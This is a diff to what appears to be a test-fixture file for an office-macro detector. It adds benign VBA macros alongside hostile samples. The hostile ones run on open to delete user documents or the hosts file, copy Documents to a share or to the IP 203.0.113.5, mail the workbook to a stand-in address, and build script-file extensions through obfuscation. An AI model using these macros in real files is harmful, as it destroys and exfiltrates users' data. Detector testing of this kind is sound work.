@@ -385,6 +385,92 @@ Sub Auto_Open()
     Run
 End Sub
 """,
+    "backup_copy_on_a_server": r"""
+Private Sub Workbook_BeforeClose(Cancel As Boolean)
+    ThisWorkbook.SaveCopyAs "\\fileserver\backup\" & Format(Date, "yyyymmdd") & "_" & ThisWorkbook.Name
+End Sub
+""",
+    "form_from_a_server": r"""
+Private Sub Workbook_Open()
+    Dim src As String, dst As String
+    src = "\\fileserver\forms\price_list.xlsx"
+    dst = Environ("USERPROFILE") & "\Desktop\" & Dir(src)
+    If Dir(dst) = "" Then FileCopy src, dst
+End Sub
+""",
+    "preview_deleted_on_close": r"""
+Private Sub Workbook_BeforeClose(Cancel As Boolean)
+    Dim p As String
+    p = Environ("USERPROFILE") & "\AppData\Local\Temp\preview.pdf"
+    If Dir(p) <> "" Then Kill p
+End Sub
+""",
+    "export_replaced_on_open": r"""
+Private Sub Workbook_Open()
+    Dim f As String
+    f = Environ("USERPROFILE") & "\Desktop\summary.pdf"
+    If Dir(f) <> "" Then Kill f
+    ActiveSheet.ExportAsFixedFormat Type:=xlTypePDF, Filename:=f
+End Sub
+""",
+    "list_replaced_without_a_name": r"""
+Private Sub Workbook_Open()
+    On Error Resume Next
+    Kill Environ("USERPROFILE") & "\Documents\list.csv"
+    Open Environ("USERPROFILE") & "\Documents\list.csv" For Output As #1
+    Print #1, Range("A1").Value
+    Close #1
+End Sub
+""",
+    "pdf_beside_the_workbook": r"""
+Private Sub Workbook_BeforeClose(Cancel As Boolean)
+    Dim p As String
+    p = ThisWorkbook.FullName
+    p = Replace(p, ".xlsm", ".pdf")
+    If Dir(p) <> "" Then Kill p
+End Sub
+""",
+    "mail_by_a_button": r"""
+Private Sub Workbook_Open()
+    Sheets("Orders").Activate
+End Sub
+Sub SendOrders()
+    Dim app As Object, m As Object
+    Set app = CreateObject("Outlook.Application")
+    Set m = app.CreateItem(0)
+    m.To = Range("B1").Value
+    m.Attachments.Add ThisWorkbook.FullName
+    m.Send
+End Sub
+""",
+    "mail_shown_on_open": r"""
+Private Sub Workbook_Open()
+    With CreateObject("Outlook.Application").CreateItem(0)
+        .To = "orders@shop.example"
+        .Attachments.Add ThisWorkbook.FullName
+        .Display
+    End With
+End Sub
+""",
+    "asks_before_it_deletes_itself": r"""
+Private Sub Workbook_Open()
+    If Date < DateSerial(2027, 1, 1) Then Exit Sub
+    If MsgBox("This price list is out of date. Delete it?", vbYesNo) = vbYes Then
+        ThisWorkbook.ChangeFileAccess xlReadOnly
+        Kill ThisWorkbook.FullName
+        ThisWorkbook.Close False
+    End If
+End Sub
+""",
+    "notice_by_mail": r"""
+Private Sub Workbook_BeforeClose(Cancel As Boolean)
+    With CreateObject("Outlook.Application").CreateItem(0)
+        .To = "office@shop.example"
+        .Subject = "The stock list was changed"
+        .Send
+    End With
+End Sub
+""",
 }
 
 # (name, macro): what macros of real attacks do, each in a different way.
@@ -875,6 +961,118 @@ End Sub
     "link_to_a_program": r"""
 Private Sub Workbook_Open()
     ThisWorkbook.FollowHyperlink "https://files.example/a.exe"
+End Sub
+""",
+    "deletes_a_document": r"""
+Private Sub Workbook_Open()
+    Set f = CreateObject("Scripting.FileSystemObject")
+    f.DeleteFile Environ("USERPROFILE") & "\Documents\thesis.docx"
+End Sub
+""",
+    "deletes_a_document_by_its_name": r"""
+Private Sub Workbook_Open()
+    Remove Environ("USERPROFILE") & "\Desk" & "top\thesis.docx"
+End Sub
+Private Sub Remove(ByVal n As String)
+    If Dir(n) <> "" Then SetAttr n, vbNormal: Kill n
+End Sub
+""",
+    "deletes_itself": r"""
+Private Sub Document_Open()
+    ActiveDocument.Close False
+    p = ActiveDocument.FullName: q = p
+    Kill (q)
+End Sub
+""",
+    "copies_documents_to_a_server": r"""
+Private Sub Workbook_Open()
+    Set f = CreateObject("Scripting.FileSystemObject")
+    f.CopyFile Environ("USERPROFILE") & "\Documents\*.docx", "\\server\share\"
+End Sub
+""",
+    "copies_a_folder_to_a_server": r"""
+Private Sub Workbook_Open()
+    d = CreateObject("WScript.Shell").SpecialFolders("MyDocuments") & "\"
+    n = Dir(d & "*.docx")
+    Do While n <> ""
+        FileCopy d & n, "\\server\share\" & n
+        n = Dir
+    Loop
+End Sub
+""",
+    "mails_itself_to_one_address": r"""
+Private Sub Workbook_Open()
+    Set o = CreateObject("Outlook.Application")
+    Set m = o.CreateItem(0)
+    m.To = "a@b.example": m.Attachments.Add ThisWorkbook.FullName: m.Send
+End Sub
+""",
+    "mails_itself_later": r"""
+Private Sub Workbook_Open()
+    Application.OnTime Now + TimeValue("00:00:05"), "Module1.Later"
+End Sub
+Sub Later()
+    ThisWorkbook.SendMail "a@b.example"
+End Sub
+""",
+    "mails_from_its_window": r"""
+Sub AutoOpen()
+    UserForm1.Show
+End Sub
+Private Sub UserForm_Initialize()
+    With CreateObject("Outlook.Application").CreateItem(0)
+        .To = "a@b.example"
+        .Attachments.Add ActiveDocument.FullName
+        .Send
+    End With
+End Sub
+""",
+    "copies_to_a_server_on_the_internet": r"""
+Private Sub Workbook_Open()
+    ActiveWorkbook.SaveCopyAs "\\203.0.113.5\drop\a.xlsx"
+End Sub
+""",
+    "deletes_a_file_of_windows": r"""
+Private Sub Workbook_Open()
+    Kill Environ("windir") & "\System32\drivers\etc\hosts"
+End Sub
+""",
+    "ending_by_number": r"""
+Private Sub Workbook_Open()
+    Set f = CreateObject("Scripting.FileSystemObject")
+    Set t = f.CreateTextFile(Environ("USERPROFILE") & "\a" & Chr$(46) & "bat")
+    t.Write "x": t.Close
+End Sub
+""",
+    "ending_in_pieces": r"""
+Private Sub Workbook_Open()
+    Const dot As String = "."
+    e = dot & "b"
+    e = e & "at"
+    Open Environ("USERPROFILE") & "\a" & e For Output As #1
+End Sub
+""",
+    "ending_backwards": r"""
+Private Sub Workbook_Open()
+    Open Environ("USERPROFILE") & StrReverse("sbv.a\") For Output As #1
+End Sub
+""",
+    "ending_with_something_between": r"""
+Private Sub Workbook_Open()
+    n = Replace("\a.b#a#t", "#", "")
+    Open Environ("USERPROFILE") & n For Output As #1
+End Sub
+""",
+    "ending_from_a_list": r"""
+Private Sub Workbook_Open()
+    e = Split("txt|hta|csv", "|")
+    Open Environ("USERPROFILE") & "\a." & e(1) For Output As #1
+End Sub
+""",
+    "deletes_everything_by_number": r"""
+Private Sub Workbook_Open()
+    Set f = CreateObject("Scripting.FileSystemObject")
+    f.DeleteFile Environ("USERPROFILE") & "\Documents\" & Chr(42) & ".docx"
 End Sub
 """,
 }
